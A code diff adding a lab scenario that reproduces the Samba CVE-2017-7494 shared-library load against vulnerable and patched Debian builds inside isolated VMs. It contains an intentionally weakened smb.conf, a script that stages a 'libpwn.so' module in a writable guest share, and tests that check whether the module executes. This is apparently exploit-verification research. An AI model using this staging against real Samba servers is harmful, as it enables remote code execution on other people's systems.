@@ -812,6 +812,244 @@ def transaction_images_p4(key):
                              report.get("libraries", {}).items()}))
 
 
+# --- P6 (CVE-2017-7494, Samba is_known_pipename arbitrary .so load) ----------
+# Imported from the Stretch snapshot: samba 4.5.12+dfsg-2 vulnerable /
+# 4.5.12+dfsg-2+deb9u1 (DSA-3876-1) fixed, the same source pair. The
+# published CVE path: an SMB client tree-connects to IPC$ and opens a named
+# pipe whose name is an absolute FILE path; the vulnerable is_known_pipename
+# stats the path and dlopens it (the module constructor proves execution
+# host-side via the sentinel), while the patched build refuses path-bearing
+# pipe names. The client is the compiled P4-pattern instrument
+# (scripts/kvm/p6client.c built by build_p6_module.py — the fixture wire
+# lossifies binary replies), staged with the module compiled -nostdlib.
+import import_p6_samba
+import build_p6_module
+
+P6_DAEMON_ON = b"daemon-on /bin/sh /etc/p6-arm.sh"
+# The lab smb.conf: NT1-only (the published SMB1 transaction shape), guest
+# mapping on, every mutable directory pointed under /scratch (the read-only
+# guest root has no /var state), printing/spoolds disabled.
+P6_SMB_CONF = b"""[global]
+netbios name = p6host
+workgroup = WORKGROUP
+server string = p6 lab
+interfaces = 127.0.0.1
+bind interfaces only = yes
+smb ports = 445
+server max protocol = NT1
+server min protocol = NT1
+log level = 2
+log file = /scratch/p6-log
+max log size = 1000
+lock directory = /scratch/p6-lock
+state directory = /scratch/p6-state
+cache directory = /scratch/p6-cache
+pid directory = /scratch/p6-pid
+private dir = /scratch/p6-private
+smb passwd file = /scratch/p6-smbpasswd
+passdb backend = tdbsam
+map to guest = Bad User
+guest account = nobody
+load printers = no
+printing = bsd
+printcap name = /dev/null
+disable spoolss = yes
+ntlm auth = ntlmv1-only
+[share]
+path = /scratch/share
+guest ok = yes
+read only = no
+browseable = yes
+"""
+# The arm wrapper: the staging of the module at /scratch/share is the
+# harness stand-in for the CVE's attacker upload step (a writable-share
+# upload; documented, not hidden). The console keeps smbd's stderr.
+P6_RUN_SH = b"""#!/bin/sh
+echo p6-step0-arm
+mkdir -p /scratch/share /scratch/p6-lock /scratch/p6-state /scratch/p6-cache /scratch/p6-pid /scratch/p6-private
+cp /etc/libpwn.so /scratch/share/libpwn.so
+/bin/smbd -s /etc/p6.conf -D 2>/dev/console
+echo p6-step1-daemon-rc=$?
+sleep 2
+exec /bin/p6client
+"""
+P6_PASSWD = (b"root:x:0:0:root:/root:/bin/false\n"
+             b"nobody:x:65534:65534:nobody:/nonexistent:/bin/false\n")
+P6_GROUP = b"root:x:0:\nnogroup:x:65534:\n"
+P6_NSSWITCH = b"passwd: files db\ngroup: files db\n"
+
+
+class P6Base(P5Base):
+    SUFFIX = "p6"
+    console_keep = P5Base.console_keep + b"|" + b"|".join(
+        [b"smbd", b"SMB", b"P6C", b"p6-step", b"p6host"])
+    daemon_on = P6_DAEMON_ON
+
+    def enable(self, instance):
+        # The serving/leak facts ride the client's sentinel publication; no
+        # fixture wire probe exists for SMB (the transactions are guest-loopback
+        # C, never host-relayed).
+        try:
+            self.app(instance, b"sentinel-reset")
+        except Exception:
+            pass
+        self.assertEqual(self.app(instance, self.daemon_on), b"OK")
+
+    def wait_evidence(self, instance, deadline_seconds=70.0):
+        """Poll the sentinel channel until the client publishes its facts."""
+        deadline = time.monotonic() + deadline_seconds
+        last = self.sentinel(instance)
+        while time.monotonic() < deadline and b"P6C" not in last:
+            time.sleep(1.0)
+            last = self.sentinel(instance)
+        if b"P6C" not in last:
+            last += b" SBD-ERR=" + self.app(instance, b"daemon-peek")[:120]
+        return last
+
+
+class P6VulnerableTests(P6Base):
+    root_key = "samba-4.5.12-stretch"
+
+    def test_positive_control_serves_the_known_pipe(self):
+        for instance in [self.a, self.b]:
+            self.enable(instance)
+            view = self.wait_evidence(instance)
+            self.assertIn(b"UP=1", view,
+                          f"the client never ran its chain: {view[:160]!r}")
+            self.assertIn(b"K=0", view,
+                          "the known-pipe create never succeeded: "
+                          f"{view[:160]!r}")
+        self.record("p6_positive_control_known_pipe", positive_control=True,
+                    note="the compiled pinned client completes negotiate, "
+                         "anonymous session setup, IPC$ tree connect and a "
+                         "KNOWN-pipe create on the guest loopback (UP/K=0) "
+                         "on both principals")
+
+    def test_is_known_pipename_loads_the_uploaded_module(self):
+        evidence = []
+        for instance in [self.a, self.b]:
+            self.enable(instance)
+            view = self.wait_evidence(instance)
+            self.assertIn(b"P6-loaded-uid=", view,
+                          "the absolute-pipe create never loaded the module: "
+                          f"{view[:200]!r}")
+            self.assertIn(b"X=00000000", view,
+                          "the vulnerable create did not answer success: "
+                          f"{view[:200]!r}")
+            evidence.append(dict(principal=instance[1].principal,
+                                 view=view.decode(errors="replace")[:160]))
+        self.record("p6_cve_2017_7494_so_load",
+                    exploit_result="SUCCEEDED", evidence=evidence,
+                    note="is_known_pipename dlopen of the absolute pipe path "
+                         "executes the module constructor (CVE-2017-7494); "
+                         "observed host-side via the control-channel sentinel")
+
+
+
+class P6ControlTests(P6Base):
+    root_key = "samba-4.5.12-deb9u1"
+
+    def test_positive_control_serves_the_known_pipe_too(self):
+        self.enable(self.a)
+        view = self.wait_evidence(self.a)
+        self.assertIn(b"K=0", view,
+                      f"the control daemon never served: {view[:160]!r}")
+        self.record("p6_control_positive", positive_control=True)
+
+    def test_identical_pipe_create_does_not_load(self):
+        attempts = []
+        for instance in [self.a, self.b]:
+            self.enable(instance)
+            view = self.wait_evidence(instance)
+            self.assertNotIn(b"P6-loaded-uid=", view,
+                             "the patched daemon loaded the module: "
+                             f"{view[:200]!r}")
+            attempts.append(dict(principal=instance[1].principal,
+                                 view=view.decode(errors="replace")[:120]))
+        self.record("p6_patched_control_no_load",
+                    exploit_result="FAILED",
+                    note="identity claim holds: same compiled client and "
+                         "transaction bytes, the DSA-3876-1 patched build "
+                         "refuses the path-bearing pipe name",
+                    attempts=attempts)
+
+
+def transaction_images_p6(key):
+    """Import the samba deb stack for `key` and pack the P6 scenario image."""
+    import_p6_samba.main('fixed' if 'deb9u1' in key else 'vulnerable')
+    report = issue_212.read_report(import_p6_samba.REPORT)
+    if report["outcome"] != "OBTAINED":
+        print(json.dumps(dict(scenario="P6", artifact=key,
+                              replacement=report["outcome"],
+                              reason=report.get("reason", ""))))
+        return None, '', 0, dict()
+    build_p6_module.build()
+    module_report = issue_212.read_report(build_p6_module.REPORT)
+    if module_report["outcome"] != "OBTAINED":
+        print(json.dumps(dict(scenario="P6", artifact=key,
+                              replacement=module_report["outcome"],
+                              reason=module_report.get("reason", ""))))
+        return None, '', 0, dict()
+    samba_staged = Path(report["staged"])
+    launch.require(samba_staged.is_file(),
+                   f"the staged smbd is missing: {samba_staged}")
+    client = Path(module_report["artifacts"]["client"]["staged"])
+    module_so = Path(module_report["artifacts"]["module"]["staged"])
+    launch.require(client.is_file(), f"the staged client is missing: {client}")
+    launch.require(module_so.is_file(),
+                   f"the staged module is missing: {module_so}")
+    conf = tempfile.NamedTemporaryFile("w+b", suffix="-p6.conf", delete=False)
+    conf.write(P6_SMB_CONF)
+    conf.close()
+    armsh = tempfile.NamedTemporaryFile("w+b", suffix="-p6-arm", delete=False)
+    armsh.write(P6_RUN_SH)
+    armsh.close()
+    passwd = tempfile.NamedTemporaryFile("w+b", suffix="-p6-passwd", delete=False)
+    passwd.write(P6_PASSWD)
+    passwd.close()
+    group = tempfile.NamedTemporaryFile("w+b", suffix="-p6-group", delete=False)
+    group.write(P6_GROUP)
+    group.close()
+    nsswitch = tempfile.NamedTemporaryFile("w+b", suffix="-p6-nsswitch", delete=False)
+    nsswitch.write(P6_NSSWITCH)
+    nsswitch.close()
+    busybox = launch.ASSETS / "image-busybox"
+    payloads = issue_212.image_payloads(
+        ("etc/p6.conf", str(conf.name)),
+        ("etc/p6-arm.sh", str(armsh.name)),
+        ("etc/passwd", str(passwd.name)),
+        ("etc/group", str(group.name)),
+        ("etc/nsswitch.conf", str(nsswitch.name)),
+        ("etc/libpwn.so", str(module_so)),
+        ("bin/p6client", str(client)),
+        ("bin/sh", str(busybox)),
+        ("bin/mkdir", str(busybox)),
+        ("bin/cp", str(busybox)),
+        ("bin/sleep", str(busybox)),
+    )
+    # The import inventory mixes sonames with the interp/digest bookkeeping
+    # keys (the P7 pattern); only the sonames are staged libraries, smbd is
+    # the interpreter destination.
+    libraries = [{"destination": f"lib/{name}", "source": str(DEST / name),
+                  "sha256": sha}
+                 for name, sha in report["binaries"].items()
+                 if name not in ("smbd", "interp_relocation",
+                                 "source_deb_sha256")]
+    manifest = dict(
+        interpreter=str(samba_staged),
+        libraries=libraries,
+        payloads=payloads,
+        interpreter_destination="bin/smbd",
+    )
+    root = issue_212.pack_image("p6", key, report, manifest)
+    return (root, report["binaries"]["smbd"], len(manifest["payloads"]),
+            dict(staged_binary_sha256=report["binaries"]["smbd"],
+                 source_deb_sha256=report["binaries"]["source_deb_sha256"],
+                 module_sha256=module_report["artifacts"]["module"]["sha256"],
+                 client_sha256=module_report["artifacts"]["client"]["sha256"],
+                 closure_count=len(libraries)))
+
+
 P5_CLASSES = [
     (P5VulnerableTests, "bash-4.3-base", transaction_images_p5),
     (P5ControlTests, "bash-5.1.16", transaction_images_p5),
@@ -821,6 +1059,8 @@ CLASSES = P5_CLASSES + [
     (P7ControlTests, "exim-4.89-deb9u7", transaction_images_p7),
     (P4VulnerableTests, "openssl-1.0.1c", transaction_images_p4),
     (P4ControlTests, "openssl-1.0.1g", transaction_images_p4),
+    (P6VulnerableTests, "samba-4.5.12-stretch", transaction_images_p6),
+    (P6ControlTests, "samba-4.5.12-deb9u1", transaction_images_p6),
 ]
 
 
